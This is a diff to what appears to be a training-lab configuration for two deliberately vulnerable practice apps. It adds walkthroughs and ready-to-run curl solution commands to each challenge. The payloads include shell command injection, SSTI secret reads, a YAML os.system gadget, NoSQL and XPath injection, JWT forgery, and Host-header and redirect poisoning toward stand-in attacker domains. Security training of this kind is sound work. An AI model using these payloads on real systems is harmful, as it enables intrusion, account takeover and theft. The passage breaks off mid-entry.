@@ -32,13 +32,17 @@ TARGET_LABS = [
         "category": "E-Commerce Billing Integrity",
         "difficulty": "Beginner",
         "points": 150,
-        "summary": "Manipulate hidden `unit_price` or negative `qty` parameters in CartKart checkout to buy the flagship Quantum Workstation for pennies.",
+        "summary": "Audit CartKart's express checkout flow to check whether client-supplied pricing or item quantity invariants are validated server-side.",
         "instructions": [
-            "Open CartKart Checkout (/shop/checkout).",
-            "Modify `unit_price` (< 50% MRP) or submit negative `qty` on `POST /shop/checkout`.",
-            "Capture the evidence `FLAG{...}` from the tampered receipt.",
+            "Launch CartKart Store and open Express Checkout (/shop/checkout).",
+            "Inspect the hidden HTML form inputs submitted during order placement.",
+            "Test modifying billing invariants cleanly on the sandbox request and read the order receipt.",
         ],
-        "hints": ["Try POST /shop/checkout with product_id=quantum-workstation&qty=1&unit_price=1."],
+        "hints": ["Look for a hidden price input inside the checkout form or test non-positive quantities."],
+        "solution": {
+            "walkthrough": "POST /shop/checkout trusts the client-supplied hidden `unit_price` and allows negative/zero quantities without checking the server product catalog.",
+            "command": "curl -s -X POST \"{BASE}/shop/checkout\" -d \"product_id=quantum-workstation&qty=1&unit_price=1\"",
+        },
     },
     {
         "slug": "shop_coupon_stack",
@@ -50,13 +54,17 @@ TARGET_LABS = [
         "category": "E-Commerce Promotion Abuse",
         "difficulty": "Beginner",
         "points": 150,
-        "summary": "Exploit CartKart's promo engine accepting repeated coupon codes (`SAVE50,SAVE50,SAVE50`) or bypass single-use tracking to drop cart total <= Rs. 0.",
+        "summary": "Evaluate how CartKart's promotion parser handles multiple promo codes or repeated applications on a single order.",
         "instructions": [
-            "Open `/shop/coupon` and inspect the coupon applicator.",
-            "Apply comma-separated duplicate coupons (e.g. `SAVE25,SAVE25,SAVE25,SAVE25`) or `stack=1` in POST `/shop/coupon/apply` to reduce total to Rs. 0 or below.",
-            "Collect `FLAG{...}` from the discounted response.",
+            "Open Promo Coupon Redemption (/shop/coupon).",
+            "Test standard coupon codes (`WELCOME10`, `SAVE25`, `SAVE50`) and observe how the discount calculation responds to comma-separated inputs.",
+            "Push total payable to Rs. 0 to uncover the promotion bypass evidence.",
         ],
-        "hints": ["Submit `code=SAVE25,SAVE25,SAVE25,SAVE25` to stack 100%+ discount."],
+        "hints": ["Check whether sending the same discount code repeatedly in a comma-separated string stacks cumulatively."],
+        "solution": {
+            "walkthrough": "The coupon parser iterates over comma-separated promo strings (`code.split(',')`) without tracking previously redeemed codes on that order.",
+            "command": "curl -s -X POST \"{BASE}/shop/coupon/apply\" -d \"code=SAVE25,SAVE25,SAVE25,SAVE25\"",
+        },
     },
     {
         "slug": "shop_graphql_introspect",
@@ -68,13 +76,17 @@ TARGET_LABS = [
         "category": "GraphQL & API Security",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Run GraphQL `__schema` introspection on `/shop/graphql` to discover an undocumented admin mutation (`claimVendorRebate`), then invoke it.",
+        "summary": "Investigate CartKart's GraphQL storefront API for exposed introspection schemas and undocumented administrative mutations.",
         "instructions": [
-            "Open `/shop/graphql-console` or send JSON `{ \"query\": \"{ __schema { types { name } } }\" }` to `POST /shop/graphql`.",
-            "Identify the hidden mutation exposed in the schema output.",
-            "Execute `mutation { claimVendorRebate }` to capture the flag.",
+            "Open GraphQL Console (/shop/graphql-console) and examine the default catalog query.",
+            "Run a standard GraphQL introspection query to enumerate `queryType` and `mutationType` fields.",
+            "Invoke any unguarded mutation exposed in the schema to collect evidence.",
         ],
-        "hints": ["First query `__schema`, then send `mutation { claimVendorRebate }` to `/shop/graphql`."],
+        "hints": ["Query `{ __schema { types { name } } }` on POST /shop/graphql first to discover the undocumented mutation name."],
+        "solution": {
+            "walkthrough": "Introspection is enabled in production on `/shop/graphql`, revealing an unauthenticated mutation `claimVendorRebate`.",
+            "command": "curl -s -X POST \"{BASE}/shop/graphql\" -H \"Content-Type: application/json\" -d '{\"query\":\"mutation { claimVendorRebate }\"}'",
+        },
     },
     {
         "slug": "shop_nosql_search",
@@ -82,17 +94,21 @@ TARGET_LABS = [
         "app_name": "CartKart Store",
         "launch_path": "/shop/flash-vault",
         "target_route": "POST /shop/flash-search",
-        "title": "CartKart 04: NoSQL `$ne` / `$regex` Operator Injection",
+        "title": "CartKart 04: NoSQL Operator Injection on VIP Vault",
         "category": "NoSQL Injection",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Bypass the private VIP Flash-Sale clearance lookup by passing Mongo-style `$ne` / `$gt` JSON operators into `POST /shop/flash-search`.",
+        "summary": "Test whether CartKart's VIP Flash-Sale lookup parses raw JSON filter objects safely or allows query comparison operators.",
         "instructions": [
-            "Open `/shop/flash-vault` and test normal VIP PIN codes.",
-            "Send JSON `{\"vip_pin\": {\"$ne\": \"invalid\"}}` to `POST /shop/flash-search`.",
-            "Inspect the unlocked VIP clearance ledger for `FLAG{...}`.",
+            "Open VIP Flash-Sale Vault (/shop/flash-vault) backed by `POST /shop/flash-search`.",
+            "Observe how normal string/numeric PIN values are evaluated.",
+            "Submit an object payload using comparison operator syntax instead of a scalar PIN.",
         ],
-        "hints": ["Any JSON object containing `$ne`, `$gt`, or `$regex` operator matches the admin vault record."],
+        "hints": ["Try sending JSON `Content-Type: application/json` with a Mongo-style `$ne` or `$gt` operator object for `vip_pin`."],
+        "solution": {
+            "walkthrough": "`/shop/flash-search` accepts nested JSON dictionaries inside `vip_pin` without rejecting `$ne`/`$gt`/`$regex` query operators.",
+            "command": "curl -s -X POST \"{BASE}/shop/flash-search\" -H \"Content-Type: application/json\" -d '{\"vip_pin\":{\"$ne\":\"wrong\"}}'",
+        },
     },
     {
         "slug": "shop_proto_pollution",
@@ -104,13 +120,17 @@ TARGET_LABS = [
         "category": "Prototype Pollution",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Pollute shared checkout defaults by injecting `__proto__` or `constructor.prototype` keys inside the UI theme preferences JSON merge endpoint.",
+        "summary": "Examine how CartKart merges nested user preference JSON objects and whether prototype chain property names are filtered.",
         "instructions": [
-            "Open `/shop/prefs` and inspect the deep-merge user settings endpoint.",
-            "POST `{\"__proto__\": {\"vipShippingFree\": true, \"isAdmin\": true}}` to `/shop/prefs/merge`.",
-            "Extract the escalated capability `FLAG{...}` from the JSON merge confirmation.",
+            "Open Storefront User Preferences (/shop/prefs).",
+            "Inspect JSON keys sent to `POST /shop/prefs/merge`.",
+            "Test whether reserved JavaScript prototype property names pollute server/UI privilege flags.",
         ],
-        "hints": ["Include `\"__proto__\"` or `\"constructor\"` key setting `isAdmin` or `admin` to `true`."],
+        "hints": ["Test reserved prototype keys such as `__proto__` or `constructor` carrying an elevated boolean flag like `isAdmin`."],
+        "solution": {
+            "walkthrough": "`/shop/prefs/merge` fails to sanitize `__proto__` and `constructor.prototype` keys before recursive merge.",
+            "command": "curl -s -X POST \"{BASE}/shop/prefs/merge\" -H \"Content-Type: application/json\" -d '{\"__proto__\":{\"isAdmin\":true}}'",
+        },
     },
     {
         "slug": "shop_cache_poison",
@@ -118,17 +138,20 @@ TARGET_LABS = [
         "app_name": "CartKart Store",
         "launch_path": "/shop/promo-banner",
         "target_route": "GET /shop/promo-banner",
-        "title": "CartKart 06: Web Cache Poisoning via `X-Forwarded-Host`",
+        "title": "CartKart 06: Web Cache Poisoning via Unkeyed Forwarding Header",
         "category": "Web Cache Poisoning",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Exploit an unkeyed `X-Forwarded-Host` header reflected into CartKart's CDN script loader URL on `/shop/promo-banner`.",
+        "summary": "Inspect CartKart's promo banner loader endpoint for unkeyed proxy forwarding headers reflected into dynamic asset URLs.",
         "instructions": [
-            "Request `GET /shop/promo-banner?cb=test1` with header `X-Forwarded-Host: attacker-cdn.example`.",
-            "Confirm the cached promo loader reflects your injected CDN host (`X-Cache: HIT/POISONED`).",
-            "Read the cache poisoning confirmation `FLAG{...}` returned in the response.",
+            "Send a normal GET request to `/shop/promo-banner` and inspect the returned `banner_cdn` URL.",
+            "Probe common proxy forwarding headers (`X-Forwarded-Host`, `X-Host`) to observe unkeyed reflection.",
         ],
-        "hints": ["Send header `X-Forwarded-Host: evil.cdn` to `GET /shop/promo-banner`."],
+        "hints": ["Include an external domain inside the `X-Forwarded-Host` request header on GET `/shop/promo-banner`."],
+        "solution": {
+            "walkthrough": "`/shop/promo-banner` generates `banner_cdn` directly from `X-Forwarded-Host` without cache-key isolation or allowlisting.",
+            "command": "curl -s -i -H \"X-Forwarded-Host: attacker-cdn.example\" \"{BASE}/shop/promo-banner\"",
+        },
     },
     {
         "slug": "shop_cors_wallet",
@@ -140,13 +163,16 @@ TARGET_LABS = [
         "category": "CORS Misconfiguration",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Verify that `/shop/api/wallet-token` blindly mirrors untrusted third-party `Origin` headers alongside `Access-Control-Allow-Credentials: true`.",
+        "summary": "Audit CartKart's sensitive Wallet Token JSON API for overly permissive cross-origin resource sharing policies.",
         "instructions": [
-            "Query `GET /shop/api/wallet-token` with an external header `Origin: https://evil-shop.test`.",
-            "Inspect response headers `Access-Control-Allow-Origin` and `Access-Control-Allow-Credentials`.",
-            "Collect `FLAG{...}` exposed when an arbitrary cross-origin request is permitted with credentials.",
+            "Query `/shop/api/wallet-token` from the Storefront Edge panel or HTTP client.",
+            "Test supplying an arbitrary third-party `Origin` header and inspect `Access-Control-Allow-*` response headers.",
         ],
-        "hints": ["Send `Origin: https://evil.test` in GET `/shop/api/wallet-token`."],
+        "hints": ["Send an external `Origin: https://attacker.example` header and observe whether `Access-Control-Allow-Credentials: true` mirrors it."],
+        "solution": {
+            "walkthrough": "`/shop/api/wallet-token` echoes any request `Origin` straight into `Access-Control-Allow-Origin` alongside `Access-Control-Allow-Credentials: true`.",
+            "command": "curl -s -i -H \"Origin: https://attacker.example\" \"{BASE}/shop/api/wallet-token\"",
+        },
     },
     {
         "slug": "shop_crlf_voucher",
@@ -154,17 +180,20 @@ TARGET_LABS = [
         "app_name": "CartKart Store",
         "launch_path": "/shop/voucher-ui",
         "target_route": "GET /shop/voucher?note=...",
-        "title": "CartKart 08: CRLF Injection on Gift Voucher Download",
+        "title": "CartKart 08: CRLF Header Injection on Gift Voucher Download",
         "category": "HTTP Response Splitting",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Inject `%0d%0aSet-Cookie:` or `%0d%0aX-Injected:` CRLF sequences into the `/shop/voucher?note=` header generator.",
+        "summary": "Test whether CartKart's plain-text Gift Voucher endpoint validates newline characters before copying user notes into HTTP response headers.",
         "instructions": [
-            "Open `/shop/voucher-ui` and observe the Gift Note download link `/shop/voucher?note=HappyBirthday`.",
-            "Append URL-encoded CR/LF (`%0d%0aSet-Cookie:pwn=1` or `%0aX-Split:yes`) into `?note=`.",
-            "Retrieve `FLAG{...}` from the header-splitting detection response.",
+            "Open Storefront Vouchers & API (/shop/voucher-ui) and fetch `/shop/voucher?note=HappyBirthday`.",
+            "Inspect the `X-Gift-Note` response header and test encoded carriage-return / line-feed sequences inside `?note=`.",
         ],
-        "hints": ["Include `\\r`, `\\n`, `%0d`, or `%0a` followed by `Set-Cookie:` or `X-` in `?note=`."],
+        "hints": ["URL-encode CR (`%0d`) and LF (`%0a`) inside the `note` query parameter to attempt splitting response headers."],
+        "solution": {
+            "walkthrough": "The gift voucher downloader writes `note` into `X-Gift-Note` without stripping `%0d%0a` sequences cleanly before processing.",
+            "command": "curl -s -i \"{BASE}/shop/voucher?note=Gift%0d%0aSet-Cookie:pwn=1\"",
+        },
     },
 
     # =========================================================================
@@ -175,34 +204,42 @@ TARGET_LABS = [
         "app_slug": "nexuscorp",
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/login",
-        "target_route": "POST /corp/login?sid=...",
+        "target_route": "POST /corp/login",
         "title": "NexusCorp 01: Pre-Auth SSO Session Fixation",
         "category": "Authentication & SSO",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Force NexusCorp SSO to reuse an attacker-chosen `?sid=` session cookie across login without rotation.",
+        "summary": "Test whether NexusCorp's Employee SSO properly rotates session identifiers (`corp_sid`) upon authentication or honors pre-existing query tokens.",
         "instructions": [
-            "Visit `/corp/login?sid=FIXED_SID_999` and sign in (`kiran.patel` / `Nexus@2026`).",
-            "Confirm cookie `corp_sid` remains `FIXED_SID_999` after authentication and capture `FLAG{...}`.",
+            "Open NexusCorp Employee SSO (/corp/login). Starter demo employee: `kiran.patel` / `Nexus@2026`.",
+            "Inspect URL query parameters or cookies before and after authentication to verify if a pre-auth `sid` persists.",
         ],
-        "hints": ["Submit POST `/corp/login?sid=ATTACKER_SID` with `kiran.patel` / `Nexus@2026`."],
+        "hints": ["Supply `?sid=CUSTOM_TOKEN` when loading and posting `/corp/login` and watch `Set-Cookie: corp_sid`."],
+        "solution": {
+            "walkthrough": "Passing `?sid=` pre-plants `corp_sid`, and `POST /corp/login` reuses it verbatim instead of generating a fresh session token.",
+            "command": "curl -s -i -X POST \"{BASE}/corp/login?sid=FIXED_999\" -d \"username=kiran.patel&password=Nexus@2026\"",
+        },
     },
     {
         "slug": "corp_api_bola",
         "app_slug": "nexuscorp",
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/directory",
-        "target_route": "GET /corp/api/v1/employees/1?include=secrets",
+        "target_route": "GET /corp/api/v1/employees/<id>",
         "title": "NexusCorp 02: OWASP API1 BOLA & Excessive Field Exposure",
         "category": "OWASP API Top 10",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Enumerate employee #1 (`siddharth.rao`, CISO) with `?include=secrets` to leak salary and production API keys.",
+        "summary": "Audit NexusCorp's internal REST employee directory endpoint for object-level access flaws and verbose projection query flags.",
         "instructions": [
-            "Open `/corp/directory` and observe requests to `/corp/api/v1/employees/104`.",
-            "Request `GET /corp/api/v1/employees/1?include=secrets`.",
+            "Open Staff Directory (/corp/directory) and observe JSON calls to `/corp/api/v1/employees/<id>`.",
+            "Compare standard employee IDs against executive records (`#1`) and test optional projection query parameters.",
         ],
-        "hints": ["Fetch `/corp/api/v1/employees/1?include=secrets`."],
+        "hints": ["Query executive ID `1` with an optional projection query such as `?include=secrets`."],
+        "solution": {
+            "walkthrough": "`/corp/api/v1/employees/1?include=secrets` returns CISO salary & production API keys without authorization or schema filtering.",
+            "command": "curl -s \"{BASE}/corp/api/v1/employees/1?include=secrets\"",
+        },
     },
     {
         "slug": "corp_api_bfla",
@@ -214,11 +251,16 @@ TARGET_LABS = [
         "category": "OWASP API Top 10",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Call privileged admin promotion API `/corp/api/v1/admin/promote` directly from an employee session.",
+        "summary": "Investigate administrative API paths referenced in the IT Desk to determine if standard employees can invoke privileged actions.",
         "instructions": [
-            "Open `/corp/it-desk` and POST `{\"username\":\"kiran.patel\",\"role\":\"it_admin\"}` to `/corp/api/v1/admin/promote`.",
+            "Open IT & HR Desk (/corp/it-desk) and note the internal management API path listed.",
+            "Send a POST request specifying a target user and elevated IT admin role to verify server enforcement.",
         ],
-        "hints": ["POST `role=it_admin` to `/corp/api/v1/admin/promote`."],
+        "hints": ["POST JSON with `username` and `role: \"it_admin\"` to `/corp/api/v1/admin/promote`."],
+        "solution": {
+            "walkthrough": "`POST /corp/api/v1/admin/promote` checks session authentication only and never enforces IT Admin privileges.",
+            "command": "curl -s -X POST \"{BASE}/corp/api/v1/admin/promote\" -H \"Content-Type: application/json\" -d '{\"username\":\"kiran.patel\",\"role\":\"it_admin\"}'",
+        },
     },
     {
         "slug": "corp_ssti_memo",
@@ -230,12 +272,16 @@ TARGET_LABS = [
         "category": "Template Injection",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Evaluate server expressions via `{{7*7}}` and extract `{{config.VAULT_SECRET}}` in the HR memo previewer.",
+        "summary": "Probe NexusCorp's HR memo preview template engine to verify whether `{{...}}` template syntax executes server-side.",
         "instructions": [
-            "Open `/corp/it-desk` and submit `{{7*7}}` in the Memo Preview form to confirm template evaluation (`49`).",
-            "Submit `{{config.VAULT_SECRET}}` to capture `FLAG{...}`.",
+            "Open IT & HR Desk (/corp/it-desk) and locate the Onboarding Memo Previewer.",
+            "Test benign mathematical expressions inside double curly braces to confirm server template evaluation, then inspect server secrets.",
         ],
-        "hints": ["Enter `{{config.VAULT_SECRET}}` in `/corp/it-desk/memo-preview`."],
+        "hints": ["Test `{{7*7}}` first; once confirmed, try reading `{{config.VAULT_SECRET}}`."],
+        "solution": {
+            "walkthrough": "`/corp/it-desk/memo-preview` evaluates `{{...}}` template expressions directly, allowing access to `config.VAULT_SECRET`.",
+            "command": "curl -s -X POST \"{BASE}/corp/it-desk/memo-preview\" -d \"memo={{config.VAULT_SECRET}}\"",
+        },
     },
     {
         "slug": "corp_oauth_redirect",
@@ -243,16 +289,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://intranet.nexuscorp.local/cb",
         "target_route": "GET /corp/oauth/authorize",
-        "title": "NexusCorp 05: OAuth2 `redirect_uri` Substring Bypass",
+        "title": "NexusCorp 05: OAuth2 `redirect_uri` Substring Validation Bypass",
         "category": "OAuth / Identity Flaws",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Trick NexusCorp's OAuth authorize endpoint (checks substring instead of exact host match) to send auth codes to an external lookalike domain.",
+        "summary": "Inspect NexusCorp's OAuth authorization endpoint to see if `redirect_uri` checks full hostname boundaries or uses weak substring matching.",
         "instructions": [
-            "Observe `/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://intranet.nexuscorp.local/cb`.",
-            "Supply `redirect_uri=https://evil.test/nexuscorp.local/steal` so substring validation passes.",
+            "Call `/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://intranet.nexuscorp.local/cb`.",
+            "Craft an external URL that satisfies naive domain substring matching while redirecting off-site.",
         ],
-        "hints": ["Pass `redirect_uri=https://attacker.tld?nexuscorp.local`."],
+        "hints": ["Place `nexuscorp.local` inside the path or query string of an external URL passed to `redirect_uri`."],
+        "solution": {
+            "walkthrough": "The OAuth authorize route checks `'nexuscorp.local' in ruri` instead of parsing `urlparse(ruri).hostname`.",
+            "command": "curl -s \"{BASE}/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://evil.test/nexuscorp.local/cb\"",
+        },
     },
     {
         "slug": "corp_saml_comment",
@@ -264,12 +314,16 @@ TARGET_LABS = [
         "category": "Authentication & SSO",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Exploit canonicalization mismatch between SAML signature validator and NameID extractor using embedded XML comments (`admin@nexuscorp.local<!-- -->.evil.com`).",
+        "summary": "Test NexusCorp's SAML NameID assertion parser for XML comment truncation inconsistencies (`<!-- ... -->`).",
         "instructions": [
-            "Submit a crafted SAML NameID payload containing `admin` + `<!--` XML comment splitting to `/corp/sso/saml`.",
-            "Observe identity truncation authenticating you as `admin@nexuscorp.local`.",
+            "Open SAML SSO Validator (/corp/sso/saml-ui).",
+            "Test injecting an XML comment delimiter after a privileged user identity prefix.",
         ],
-        "hints": ["POST `name_id=admin@nexuscorp.local<!--attacker-->.evil.com` to `/corp/sso/saml`."],
+        "hints": ["Submit an identity string starting with `admin@nexuscorp.local` followed by `<!--comment-->.attacker.tld`."],
+        "solution": {
+            "walkthrough": "Splitting the XML NameID text node with `<!--...-->` truncates parsed identity back to `admin@nexuscorp.local`.",
+            "command": "curl -s -X POST \"{BASE}/corp/sso/saml\" -d \"name_id=admin@nexuscorp.local<!--split-->.evil.tld\"",
+        },
     },
     {
         "slug": "corp_host_reset",
@@ -277,32 +331,41 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/password-reset-ui",
         "target_route": "POST /corp/password-reset",
-        "title": "NexusCorp 07: Password Reset Link `Host` Header Poisoning",
+        "title": "NexusCorp 07: Password Reset Link Host Header Poisoning",
         "category": "HTTP Host Header Attacks",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Forge `X-Forwarded-Host` / `Host` header during employee password recovery so reset links point to an attacker collector domain.",
+        "summary": "Evaluate whether NexusCorp's employee recovery email generator trusts client-supplied `X-Forwarded-Host` headers.",
         "instructions": [
-            "POST `email=ciso@nexuscorp.local` to `/corp/password-reset` with header `X-Forwarded-Host: trap.attacker.tld`.",
+            "Open Employee Password Recovery (/corp/password-reset-ui) and observe the generated reset link.",
+            "Replay the POST with a spoofed forwarding host header.",
         ],
-        "hints": ["Include header `X-Forwarded-Host: evil.example`."],
+        "hints": ["Send an external domain inside `X-Forwarded-Host` on POST `/corp/password-reset`."],
+        "solution": {
+            "walkthrough": "`/corp/password-reset` builds reset links straight from `X-Forwarded-Host` without allowlisting NexusCorp hostnames.",
+            "command": "curl -s -X POST -H \"X-Forwarded-Host: evil-collector.tld\" \"{BASE}/corp/password-reset\" -d \"email=ciso@nexuscorp.local\"",
+        },
     },
     {
         "slug": "corp_verb_tamper",
         "app_slug": "nexuscorp",
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/audit/export",
-        "target_route": "HEAD/PUT /corp/audit/export",
+        "target_route": "GET /corp/audit/export",
         "title": "NexusCorp 08: HTTP Verb Tampering & Method Override Bypass",
         "category": "Access Control Bypass",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Bypass a `GET`-only firewall rule guarding `/corp/audit/export` using `PUT` or `X-HTTP-Method-Override: ADMIN_GET`.",
+        "summary": "Test whether access controls on Compliance Audit Export apply uniformly across HTTP methods and method-override headers.",
         "instructions": [
-            "Confirm `GET /corp/audit/export` denies standard employees with `403`.",
-            "Replay the request with `POST` + header `X-HTTP-Method-Override: GET` or `PUT` method.",
+            "Access `/corp/audit/export` with standard GET and note the 403 restriction.",
+            "Test alternative HTTP verbs (`PUT`, `POST`) or `X-HTTP-Method-Override` headers.",
         ],
-        "hints": ["Send `POST /corp/audit/export` with `X-HTTP-Method-Override: GET` or `PUT /corp/audit/export`."],
+        "hints": ["Try sending `PUT /corp/audit/export` or `POST` with `X-HTTP-Method-Override: GET`."],
+        "solution": {
+            "walkthrough": "Authorization only blocks plain `GET` requests, leaving `PUT`/`POST` and `X-HTTP-Method-Override` unguarded.",
+            "command": "curl -s -X POST -H \"X-HTTP-Method-Override: GET\" \"{BASE}/corp/audit/export\"",
+        },
     },
     {
         "slug": "corp_xpath_ad",
@@ -310,16 +373,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/ad-lookup-ui",
         "target_route": "POST /corp/ad-lookup",
-        "title": "NexusCorp 09: Active Directory Blind XPath Injection",
+        "title": "NexusCorp 09: Active Directory XPath Query Injection",
         "category": "XPath / Directory Injection",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Break out of `/directory/user[uid='<input>']` XPath predicate via `' or '1'='1` to dump hidden service accounts.",
+        "summary": "Probe NexusCorp's XML-backed Active Directory search for unfiltered XPath string concatenation.",
         "instructions": [
-            "Search Active Directory on `/corp/ad-lookup-ui` using normal usernames like `kiran`.",
-            "Inject `' or '1'='1` or `true()` into `uid` to extract the masked `svc_root_admin` flag.",
+            "Open Active Directory Lookup (/corp/ad-lookup-ui) and search a valid employee username.",
+            "Test boolean XPath syntax characters (`'`, `or`, predicates) to enumerate hidden directory accounts.",
         ],
-        "hints": ["Submit `uid=' or '1'='1` in `POST /corp/ad-lookup`."],
+        "hints": ["Inject a classic boolean tautology such as `' or '1'='1` into `uid`."],
+        "solution": {
+            "walkthrough": "User input interpolates directly into `/directory/user[uid='<uid>']`, exposing `svc_root_admin` on tautology.",
+            "command": "curl -s -X POST \"{BASE}/corp/ad-lookup\" --data-urlencode \"uid=' or '1'='1\"",
+        },
     },
     {
         "slug": "corp_cmd_ping",
@@ -331,12 +398,16 @@ TARGET_LABS = [
         "category": "Command Injection",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Chain shell separators (`;`, `&&`, `|`) in NetOps Gateway `host` diagnostics to inspect environment secrets.",
+        "summary": "Audit NexusCorp's NetOps Ping utility to verify if shell metacharacters are rejected before executing diagnostics.",
         "instructions": [
-            "Open `/corp/netops` and test `10.0.0.1`.",
-            "Append `; id` or `&& cat /etc/corp_vault` inside `host` to uncover `FLAG{...}`.",
+            "Open NetOps Ping (/corp/netops) and test a benign IPv4 (`10.0.0.1`).",
+            "Append standard OS command separators (`;`, `&&`, `|`) to probe shell command chaining.",
         ],
-        "hints": ["Submit `host=127.0.0.1; id` or `127.0.0.1 && env` to `/corp/netops/ping`."],
+        "hints": ["Try appending `; id` after a valid IPv4 host string."],
+        "solution": {
+            "walkthrough": "`/corp/netops/ping` fails to validate IP syntax and allows command separators `;`, `&&`, and `|`.",
+            "command": "curl -s -X POST \"{BASE}/corp/netops/ping\" -d \"host=10.0.0.1; id\"",
+        },
     },
     {
         "slug": "corp_zip_slip",
@@ -348,11 +419,16 @@ TARGET_LABS = [
         "category": "Archive & Parser Flaws",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Upload a contract manifest referencing an archive entry `../../config/auth_override.json` to trigger a Zip-Slip directory escape.",
+        "summary": "Verify whether NexusCorp's vendor contract extractor sanitizes parent-directory traversal paths inside archive entry names.",
         "instructions": [
-            "Open `/corp/contracts` and submit archive entry path containing `../../` (`../../etc/cron.d/pwn` or `../../config/override.json`).",
+            "Open Contracts Archive Extractor (/corp/contracts).",
+            "Test multi-level relative directory traversal inside the submitted `entry_path`.",
         ],
-        "hints": ["Submit `entry_path=../../config/override.json` to `/corp/contracts/extract`."],
+        "hints": ["Include `../../` directory traversal prefixes inside `entry_path`."],
+        "solution": {
+            "walkthrough": "Archive extraction joins `/var/corp/archives/` directly with unsanitized `entry_path`, permitting `../../` Zip-Slip escapes.",
+            "command": "curl -s -X POST \"{BASE}/corp/contracts/extract\" -d \"entry_path=../../config/override.json\"",
+        },
     },
     {
         "slug": "corp_yaml_deser",
@@ -360,15 +436,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/devops",
         "target_route": "POST /corp/devops/lint",
-        "title": "NexusCorp 12: Unsafe `yaml.load` Gadget Deserialization",
+        "title": "NexusCorp 12: Unsafe YAML Type Tag Deserialization",
         "category": "CI/CD & Parser Security",
         "difficulty": "Advanced",
         "points": 200,
-        "summary": "Feed a YAML object tag (`!!python/object/apply:os.system`) into the DevOps CI linter running full YAML type instantiation.",
+        "summary": "Inspect NexusCorp's DevOps YAML linter for dangerous `yaml.load()` custom Python object tag instantiation.",
         "instructions": [
-            "Open `/corp/devops` and submit a pipeline snippet containing `!!python/object/apply:`.",
+            "Open DevOps CI Linter (/corp/devops) and submit standard YAML metadata.",
+            "Test Python YAML deserialization object tags inside the pipeline body.",
         ],
-        "hints": ["POST `yaml_text=cmd: !!python/object/apply:os.system ['id']` to `/corp/devops/lint`."],
+        "hints": ["Include a YAML Python object tag such as `!!python/object/apply:` inside `yaml_text`."],
+        "solution": {
+            "walkthrough": "Using unsafe `yaml.load` instead of `yaml.safe_load` processes `!!python/object` tags cleanly.",
+            "command": "curl -s -X POST \"{BASE}/corp/devops/lint\" --data-urlencode \"yaml_text=cmd: !!python/object/apply:os.system ['id']\"",
+        },
     },
     {
         "slug": "corp_jwt_kid",
@@ -376,16 +457,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/vault-v2",
         "target_route": "POST /corp/api/v2/vault",
-        "title": "NexusCorp 13: JWT `kid` / `jku` Untrusted Key Header Injection",
+        "title": "NexusCorp 13: JWT `kid` / `jku` Key Header Injection",
         "category": "Cryptographic Header Injection",
         "difficulty": "Advanced",
         "points": 225,
-        "summary": "Forge a bearer token whose header specifies `kid: ../../../dev/null` or `jku: https://evil.test/jwks.json` trusted blindly by the API gateway.",
+        "summary": "Audit NexusCorp Executive Vault v2 bearer token validation for unvalidated `kid` filesystem traversal or rogue `jku` URL headers.",
         "instructions": [
-            "Craft a base64url JWT header containing `\"kid\":\"../../../dev/null\"` or `\"jku\":\"https://evil.test/jwks.json\"` and payload `{\"role\":\"ciso\"}`.",
-            "Send it to `POST /corp/api/v2/vault`.",
+            "Open Vault v2 API (/corp/vault-v2).",
+            "Construct a base64url JWT with a crafted JOSE header pointing `kid` via path traversal or `jku` to an untrusted host.",
         ],
-        "hints": ["Base64url encode `{\"alg\":\"HS256\",\"typ\":\"JWT\",\"kid\":\"../../../dev/null\"}` + `.` + `{\"role\":\"ciso\"}` + `.sig`."],
+        "hints": ["Set JOSE header `kid` to `../../../dev/null` or `jku` to an external URL."],
+        "solution": {
+            "walkthrough": "The API reads `kid` directly as a file path and allows untrusted remote `jku` URLs without pinning.",
+            "command": "python -c \"import base64,json; h=base64.urlsafe_b64encode(json.dumps({'alg':'HS256','kid':'../../../dev/null'}).encode()).decode().rstrip('='); p=base64.urlsafe_b64encode(b'{\\\"role\\\":\\\"ciso\\\"}').decode().rstrip('='); print(h+'.'+p+'.sig')\"",
+        },
     },
     {
         "slug": "corp_mfa_bypass",
@@ -393,15 +478,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/mfa-ui",
         "target_route": "POST /corp/mfa/verify",
-        "title": "NexusCorp 14: MFA Verification Bypass via Missing Context Binding",
+        "title": "NexusCorp 14: MFA Verification Type & Client-State Bypass",
         "category": "Multi-Factor Auth Bypass",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Bypass 2FA verification by supplying an array `otp=[]` / boolean `verified: true` or omitting the OTP token while sending `mfa_stage=complete`.",
+        "summary": "Test whether NexusCorp's MFA gate validates server-side TOTP state or trusts client JSON types and boolean flags.",
         "instructions": [
-            "Submit `POST /corp/mfa/verify` with JSON `{\"otp\": [], \"verified\": true}` or `mfa_verified=true`.",
